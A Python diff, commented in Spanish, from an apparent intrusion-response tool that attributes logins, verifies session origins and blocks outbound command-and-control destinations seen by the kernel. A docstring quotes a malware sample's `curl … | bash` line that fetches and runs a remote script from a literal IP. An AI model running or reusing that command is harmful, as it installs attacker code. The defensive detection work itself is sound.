@@ -130,7 +130,10 @@ def actor_of(finding: dict) -> tuple[str | None, list[str]]:
     """(cuenta a la que se atribuye el hallazgo, IP de origen que trae). None si no se puede atribuir."""
     kind = finding.get("kind")
     t = finding.get("target") if isinstance(finding.get("target"), dict) else {}
-    if kind in ("login_users", "credential_guessed", "service_login_new"):
+    if kind == "login_users":
+        user, _, ip = str(t.get("user") or "").partition("@")
+        return (user or None), (_verified_origins(user, ip, finding) if user else [])
+    if kind in ("credential_guessed", "service_login_new"):
         user, _, ip = str(t.get("user") or "").partition("@")
         ips = [ip or str(t.get("ip") or "")]
         return (user or None), [i for i in ips if i]
@@ -169,6 +172,48 @@ def actor_of(finding: dict) -> tuple[str | None, list[str]]:
         if owner:
             return owner, []
     return None, []
+
+
+def _verified_origins(user: str, ip: str, finding: dict) -> list[str]:
+    """La IP de origen de un acceso nuevo, solo si se puede creer (revisión 0.1.2, 03-H3). Un `login_users` sale de
+    `who` (utmp), y con utempter cualquier usuario con un pty escribe ahí el origen que quiera: la IP del
+    administrador acababa bloqueada sin plazo al confirmarse la intrusión. Vale la que escribió el sshd de root en su
+    unidad (el journal: `access` con `vouched`, revisión S3), o la que el kernel o logind confirman para una sesión viva
+    de esa cuenta desde ESA IP. Si no, ninguna: nunca se sustituye por las demás sesiones de la cuenta (revisión O5:
+    en una cuenta compartida serían las de otras personas); el origen de la intrusión lo da, si se puede, la sesión de
+    sus propios procesos (`note_session_origins`)."""
+    from arx.modules import response, selfnet
+    c = selfnet.canon(ip)
+    for access in (finding.get("access"), (finding.get("target") or {}).get("access")):
+        if c and isinstance(access, dict) and access.get("method") and access.get("vouched") \
+                and selfnet.canon(access.get("origin")) == c:
+            return [c]
+    try:
+        return [c] if c and response.has_live_session(user, c) else []
+    except Exception:  # noqa: BLE001 - sin poder comprobarlo, ninguna IP: la cuenta se contiene igual
+        return []
+
+
+def _session_origins_of(pids: list[int], uid: int | None = None) -> list[str]:
+    """Revisión O5: el origen de los procesos del actor, por SU sesión: su sessionid y loginuid (los pone el kernel)
+    llevan a su sesión de logind, y de ahí a la conexión de su sshd verificado. Lo que no se puede ligar, no se da."""
+    from arx.modules import response
+    out: list[str] = []
+    for pid in pids[:4]:
+        try:
+            ip = response.session_origin_of_pid(pid, uid)
+        except Exception:  # noqa: BLE001
+            ip = None
+        if ip and ip not in out:
+            out.append(ip)
+    return out
+
+
+def _uid_of(user: str) -> int | None:
+    try:
+        return pwd.getpwnam(user).pw_uid
+    except KeyError:
+        return None
 
 
 def privilege(user: str) -> str:
@@ -665,7 +710,7 @@ def note(findings: list[dict], now: datetime | None = None, d: dict | None = Non
                                                              "ip", "port", "births", "start", "category",
                                                              "internal")}}})
         seen[fp] = a["signals"][-1]
-        for ip in ips:
+        for ip in ips + _session_origins_of(_recorded_pids(t), _uid_of(user)):
             if ip and ip not in a["ips"]:
                 a["ips"].append(ip)
     _prune(d, now)
@@ -783,7 +828,9 @@ ARTIFACT_MAX = 64 * 1024
 def _artifact_c2(user: str) -> list[tuple[str, int]]:
     """Las direcciones IP literales que nombran los scripts y el crontab que dejó la cuenta (señuelo: `.c` hace
     `curl -s 195.24.237.240/.x/black3 | bash`): un malware nombra a su C2. Solo IP literales, nunca nombres (un
-    script puede citar github.com, que es de todos)."""
+    script puede citar github.com, que es de todos). Revisión 0.1.2, 03-H5: lo que alguien ESCRIBE en un fichero no
+    elige qué se corta (un `/tmp/u.sh` con las IP de Telegram, de la IA y del espejo dejaba al servidor sin alertas ni
+    actualizaciones): esto va al informe; se corta solo lo que el kernel vio salir de la cuenta."""
     import stat as _stat
     try:
         uid = pwd.getpwnam(user).pw_uid
@@ -823,36 +870,120 @@ def _artifact_c2(user: str) -> list[tuple[str, int]]:
     return out[:C2_MAX]
 
 
+# Las señales cuyo destino (ip, puerto) lo vio el kernel salir de un proceso del actor (sus sockets en /proc/net): una
+# reverse shell, un minero conectado a su pool, un contacto con un C2 conocido. Lo demás (una línea de log) no.
+_KERNEL_SEEN_KINDS = frozenset({"reverse_shell", "cryptominer", "c2_contact", "attack_tool", "fileless_exec"})
+# …y las que prueban que ese destino es un C2 (sin plazo hasta que decida una persona); lo demás, C2_OBSERVED_TTL_MIN
+C2_EVIDENCE_KINDS = frozenset({"reverse_shell", "cryptominer", "c2_contact", "intel_ip"})
+C2_OBSERVED_TTL_MIN = 24 * 60
+
+
+def _vaccinated(ip: str) -> bool:
+    """¿Lo nombra una vacuna vigente? (lo ha visto atacar otro Arx y ASL lo revisó)"""
+    try:
+        from arx.modules import vaccines
+        return bool(vaccines._vaccine_for_ip(ip, vaccines._active()))
+    except Exception:  # noqa: BLE001
+        return False
+
+
+def _live_destinations(uid: int) -> list[tuple[str, int]]:
+    """Los destinos de las conexiones salientes que la cuenta tiene AHORA abiertas (los sockets del kernel con su
+    dueño): lo que netnew aún no recuerda (Arx recién arrancado, NFLOG sin cargar)."""
+    from arx.modules import recon, response, selfnet
+    out = []
+    try:
+        listening = {int(str(p.get("local") or "").rsplit(":", 1)[-1]) for p in recon.collect_ports()
+                     if str(p.get("local") or "").rsplit(":", 1)[-1].isdigit()}
+        conns = recon.connection_owners()
+    except Exception:  # noqa: BLE001
+        return out
+    for c in conns:
+        pid = c.get("pid")
+        if c.get("state") not in ("ESTABLISHED", "SYN_SENT") or not isinstance(pid, int) \
+                or c.get("local_port") in listening or response._proc_uid(pid) != uid:
+            continue
+        ip = selfnet.canon(c.get("remote_ip"))
+        if ip and isinstance(c.get("remote_port"), int):
+            out.append((ip, c["remote_port"]))
+    return out
+
+
 def _cut_c2(user: str, actor: dict, extra: list | None = None) -> list[str]:
-    """Los destinos externos de la cuenta, cortados en salida (solo los suyos: lo compartido con otras cuentas, no)."""
+    """Los destinos externos de la cuenta, cortados en salida. Revisión 0.1.2, 03-H5: solo los que el KERNEL vio salir
+    de la cuenta (la memoria de conexiones nuevas de netnew, sus sockets abiertos ahora y los que traían sus señales
+    de red); los que solo aparecen escritos en sus ficheros (`extra`) van al informe. Nunca lo intocable (selfnet) ni
+    lo que otra cuenta o un servicio del sistema también usa (`response.c2_keep_reason`)."""
     import ipaddress
 
-    from arx.modules import netnew, response
+    from arx.modules import netnew, response, selfnet
     try:
         uid = pwd.getpwnam(user).pw_uid
     except KeyError:
         return []
     since = _since(actor)
-    dests = list(netnew.destinations(uid, since)) + list(extra or [])
+    # los procesos de sus señales (y, en cut_c2, sus descendientes): lo que comparte socket con ellos es suyo aunque
+    # corra con otro programa (revisión de la pista: un webshell dentro de php-fpm.service)
+    actor_pids = sorted({p for s in actor.get("signals") or [] for p in _recorded_pids((s.get("finding") or {})
+                                                                                         .get("target") or {})})
+    seen_by_kernel = list(netnew.destinations(uid, since)) + _live_destinations(uid)
+    evidence: set = set()   # revisión S5: lo que es un C2 con pruebas (no solo «la cuenta habló con él»)
     for s in actor.get("signals") or []:   # lo que ya traía una señal (una reverse shell, una conexión de minero)
-        t = (s.get("finding") or {}).get("target") or {}
-        if t.get("ip") and isinstance(t.get("port"), int) and (s.get("finding") or {}).get("kind") != "auth_bruteforce":
-            dests.append((str(t["ip"]), t["port"]))
-    out, seen = [], set()
-    for ip, port in dests:
-        if (ip, port) in seen or port in C2_SKIP_PORTS or len(seen) >= C2_MAX:
+        fi = s.get("finding") or {}
+        t = fi.get("target") or {}
+        if t.get("ip") and isinstance(t.get("port"), int) and fi.get("kind") in _KERNEL_SEEN_KINDS:
+            seen_by_kernel.append((str(t["ip"]), t["port"]))
+            if fi.get("kind") in C2_EVIDENCE_KINDS:
+                evidence.add((selfnet.canon(t["ip"]), t["port"]))
+    window = min(since, time.time() - netnew.KEEP_S)   # revisión S5: lo que otra cuenta usó en todo lo que se recuerda
+    service = privilege(user) == "service"
+    usual = []
+    out, seen, pairs = [], set(), []
+    for ip, port in seen_by_kernel:
+        ip = selfnet.canon(ip)
+        if ip is None or (ip, port) in seen or port in C2_SKIP_PORTS:
             continue
         seen.add((ip, port))
-        try:
-            if not ipaddress.ip_address(ip).is_global:
+        pairs.append((ip, port, (ip, port) in evidence or _vaccinated(ip)))
+    # verificación final A: primero lo que tiene prueba de C2 (la reverse shell, el pool, lo vacunado), y el tope cuenta
+    # solo los intentos de corte: dieciséis pares cualesquiera (o privados, o compartidos) ya no dejan el C2 probado sin
+    # procesar
+    pairs.sort(key=lambda p: not p[2])
+    attempts = 0
+    for ip, port, proven in pairs:
+        if attempts >= C2_MAX:
+            break
+        if not ipaddress.ip_address(ip).is_global or netnew.shared(ip, port, uid, window):
+            continue   # lo que también usa otra cuenta (un espejo, un DNS) ni se intenta; cut_c2 mira además los sockets
+        # sin plazo solo un C2 con pruebas: el canal de una reverse shell, el pool de un minero, un C2 conocido o una
+        # dirección de una vacuna. Que la nombren sus ficheros no basta: el atacante controla el fichero y la conexión
+        # (verificación S-S5). Lo demás que vio el kernel se corta con plazo, y nunca lo que la cuenta ya usaba antes
+        # de la primera señal (su SMTP, su pasarela de pago, su S3); en una cuenta de servicio, solo si lo tiene un
+        # proceso del propio actor (verificación O-N2)
+        if not proven:
+            first = netnew.first_seen(uid, ip, port)
+            if (first is not None and first < since) or (service and not response.flow_of_actor(ip, port, actor_pids)):
+                usual.append((ip, port))
                 continue
-        except ValueError:
-            continue
-        if netnew.shared(ip, port, uid, since):
-            continue
-        done = response.cut_c2(ip, port, user)
+        attempts += 1
+        # verificación final B: el comienzo del ataque para ESE destino (la primera señal o la primera vez que la cuenta
+        # habló con él), como en la reverse shell: con _since(actor), un C2 con el que la cuenta ya había hablado antes
+        # de la primera señal pasaba por «de la aplicación» en un worker hermano y no se cortaba
+        done = response.cut_c2(ip, port, user, ttl_min=None if proven else C2_OBSERVED_TTL_MIN, uid=uid,
+                               since=response.attack_since(uid, ip, port) or since, pids=actor_pids, proven=proven)
         if done:
             out.append(done)
+    if usual:
+        out.append(tr("destinations it already used before the first signal, or that no process of the attacker holds, "
+                      "not cut (for your review): {list}", list=", ".join(f"{ip}:{port}" for ip, port in usual[:C2_MAX])))
+    named = []
+    for ip, port in extra or []:
+        c = selfnet.canon(ip)
+        if c and (c, port) not in seen and ipaddress.ip_address(c).is_global and (c, port) not in named:
+            named.append((c, port))
+    if named:
+        out.append(tr("addresses named in the files it left, not cut (the kernel never saw it connect to them; for "
+                      "your review): {list}", list=", ".join(f"{ip}:{port}" for ip, port in named[:C2_MAX])))
     return out
 
 
